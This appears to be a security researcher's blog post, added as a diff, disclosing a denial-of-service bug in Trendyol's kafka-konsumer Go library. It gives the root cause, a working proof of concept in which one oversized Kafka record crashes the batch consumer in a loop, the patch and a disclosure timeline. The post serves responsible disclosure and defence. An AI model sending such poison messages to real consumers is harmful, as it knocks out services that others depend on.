@@ -1,0 +1,165 @@
+---
+title: "Trendyol kafka-konsumer: Batch Consumer Panic DoS (CVE-2026-124465)"
+summary: "Technical breakdown of CVE-2026-124465 in Trendyol/kafka-konsumer (>= 2.3.3, < 2.6.18), where a single oversized Kafka record triggers an unhandled panic and persistent crash loop, and its fix in v2.6.18."
+publishedAt: "2026-11-08"
+tag: "Cybersecurity"
+image: "/images/trendyol.jpg"
+keywords:
+  - "CVE-2026-124465"
+  - "cve-2026-124465"
+  - "trendyol cve"
+  - "trendyol vulnerability"
+  - "trendyol kafka-konsumer"
+  - "kafka-konsumer dos"
+  - "GHSA-jjgw-p88q-qrxr"
+  - "GHSA-5hcw-679g-g6cq"
+  - "CWE-617"
+  - "efe kirbas trendyol"
+  - "efe k"
+---
+
+## Overview
+
+During a source code review of [`Trendyol/kafka-konsumer`](https://github.com/Trendyol/kafka-konsumer), Trendyol's open-source Go Kafka consumer library, I found a denial of service vulnerability affecting versions **2.3.3 through 2.6.17** (`CVE-2026-124465` / `GHSA-jjgw-p88q-qrxr`).
+
+When `BatchConfiguration.MessageGroupByteSizeLimit` is enabled, a single Kafka record larger than the configured byte limit causes `chunkMessagesOptimized` in `batch_consumer.go` to call `panic(...)` before the application callback runs and before offsets are committed. Any producer able to publish to the consumed topic can trigger a persistent consumer crash loop with one poison message.
+
+| Property | Details |
+|---|---|
+| **CVE Identifier** | [CVE-2026-124465](https://www.cve.org/CVERecord?id=CVE-2026-124465) |
+| **GHSA Identifier** | [GHSA-jjgw-p88q-qrxr](https://github.com/Trendyol/kafka-konsumer/security/advisories/GHSA-jjgw-p88q-qrxr) / [GHSA-5hcw-679g-g6cq](https://github.com/advisories/GHSA-5hcw-679g-g6cq) |
+| **Target Package** | `github.com/Trendyol/kafka-konsumer` (Go) |
+| **Affected Versions** | `>= 2.3.3, < 2.6.18` |
+| **Fixed Version** | `v2.6.18` |
+| **Weakness** | CWE-617 (Reachable Assertion) |
+| **Severity** | High (CVSS 4.0: 7.1) / Medium (CVSS 3.1: 6.5) |
+| **Researcher** | Efe KIRBAŞ |
+| **Status** | Patched in `v2.6.18` |
+
+---
+
+## Root Cause Analysis
+
+In [`batch_consumer.go`](https://github.com/Trendyol/kafka-konsumer/blob/v2.6.17/batch_consumer.go#L204-L264) (v2.6.17), `batchConsumer.consume` (lines 245–264) calls `chunkMessagesOptimized` (lines 204–225) while flushing incoming messages into batches, prior to invoking `BatchConsumeFn` and prior to committing Kafka offsets.
+
+When `chunkByteSize` (`MessageGroupByteSizeLimit`) is set to a positive value, `chunkMessagesOptimized` checks whether appending the next record would exceed the byte limit. If `currentChunk` is empty (meaning the single record on its own is larger than `MessageGroupByteSizeLimit`), the function unconditionally panicked:
+
+```go
+// batch_consumer.go (v2.6.17)
+if len(currentChunk) >= chunkSize || (chunkByteSize > 0 && currentChunkBytes+messageByteSize > chunkByteSize) {
+    if len(currentChunk) == 0 {
+        panic(fmt.Sprintf("invalid chunk byte size (messageGroupByteSizeLimit) %d, "+
+            "message byte size is %d, bigger!, increase chunk byte size limit", chunkByteSize, messageByteSize))
+    }
+    chunks = append(chunks, currentChunk)
+    currentChunk = make([]*Message, 0, chunkSize)
+    currentChunkBytes = 0
+}
+```
+
+Because the panic is unrecovered inside the consumer loop:
+1. The Go process crashes before `BatchConsumeFn` ever executes.
+2. The Kafka offset for the oversized record is never committed.
+3. Under Kubernetes, systemd, or any process supervisor, the restarted consumer immediately re-reads the exact same uncommitted offset and panics again.
+
+This triggers whenever a consumer configures a positive `MessageGroupByteSizeLimit` and receives a record larger than that limit (while still within the broker and reader `MaxBytes` ceiling).
+
+---
+
+## Proof of Concept
+
+Create a topic named `input` on a local Kafka broker (`localhost:9092`) and start a batch consumer with `MessageGroupByteSizeLimit: 1024`:
+
+```go
+consumer, err := konsumer.NewConsumer(&konsumer.ConsumerConfig{
+    Reader: konsumer.ReaderConfig{
+        Brokers:  []string{"localhost:9092"},
+        Topic:    "input",
+        GroupID:  "crash-repro",
+        MaxBytes: 2 << 20,
+    },
+    Concurrency: 1,
+    BatchConfiguration: &konsumer.BatchConfiguration{
+        MessageGroupLimit:         1,
+        MessageGroupByteSizeLimit: 1024,
+        BatchConsumeFn: func([]*konsumer.Message) error {
+            return nil
+        },
+    },
+})
+if err != nil {
+    log.Fatal(err)
+}
+consumer.Consume()
+select {}
+```
+
+Using `github.com/segmentio/kafka-go`, publish a single record whose value is 1,025 bytes:
+
+```go
+writer := &kafkaio.Writer{
+    Addr:  kafkaio.TCP("localhost:9092"),
+    Topic: "input",
+}
+defer writer.Close()
+
+err := writer.WriteMessages(
+    context.Background(),
+    kafkaio.Message{Value: bytes.Repeat([]byte("A"), 1025)},
+)
+if err != nil {
+    log.Fatal(err)
+}
+```
+
+**Observed result:** The consumer exits immediately with a panic containing `invalid chunk byte size`. `BatchConsumeFn` is never invoked, and restarting the process replays the same offset into another crash.
+
+---
+
+## Impact
+
+- **Availability (DoS):** Any producer or attacker with write access to the consumed Kafka topic can halt batch consumer services with a single poison message.
+- **No Confidentiality or Integrity Impact:** The issue crashes the consumer process without exposing or corrupting stored data.
+
+---
+
+## Remediation in v2.6.18
+
+Trendyol patched the vulnerability in commit [`a290c08`](https://github.com/Trendyol/kafka-konsumer/commit/a290c08b81c70c2d5d4e1f40e4997eae34306078) and shipped [`v2.6.18`](https://github.com/Trendyol/kafka-konsumer/releases/tag/v2.6.18).
+
+Instead of panicking when `len(currentChunk) == 0`, the batcher now flushes only non-empty chunks and lets an oversized record that cannot be split run inside its own single-message batch:
+
+```go
+// batch_consumer.go (v2.6.18)
+if len(currentChunk) >= chunkSize || (chunkByteSize > 0 && currentChunkBytes+messageByteSize > chunkByteSize) {
+    if len(currentChunk) > 0 {
+        chunks = append(chunks, currentChunk)
+        currentChunk = make([]*Message, 0, chunkSize)
+        currentChunkBytes = 0
+    }
+}
+```
+
+Users running `github.com/Trendyol/kafka-konsumer` versions `2.3.3` through `2.6.17` should upgrade to `v2.6.18` or later.
+
+---
+
+## Disclosure Timeline
+
+| Date | Event |
+|---|---|
+| 16 Oct 2026 | Reported privately via GitHub Security Advisories (`GHSA-jjgw-p88q-qrxr`) |
+| 18 Oct 2026 | Report accepted by maintainer (`@Abdulsametileri`); fix committed (`a290c08`) |
+| 21 Oct 2026 | `GHSA-jjgw-p88q-qrxr` published and release `v2.6.18` shipped |
+| 08 Nov 2026 | `CVE-2026-124465` and Global Advisory (`GHSA-5hcw-679g-g6cq`) published |
+
+---
+
+## References
+
+- [CVE-2026-124465 on cve.org](https://www.cve.org/CVERecord?id=CVE-2026-124465)
+- [NVD Entry: CVE-2026-124465](https://nvd.nist.gov/vuln/detail/CVE-2026-124465)
+- [Trendyol Security Advisory (GHSA-jjgw-p88q-qrxr)](https://github.com/Trendyol/kafka-konsumer/security/advisories/GHSA-jjgw-p88q-qrxr)
+- [GitHub Advisory Database (GHSA-5hcw-679g-g6cq)](https://github.com/advisories/GHSA-5hcw-679g-g6cq)
+- [Fix Commit (a290c08)](https://github.com/Trendyol/kafka-konsumer/commit/a290c08b81c70c2d5d4e1f40e4997eae34306078)
+- [Release v2.6.18](https://github.com/Trendyol/kafka-konsumer/releases/tag/v2.6.18)
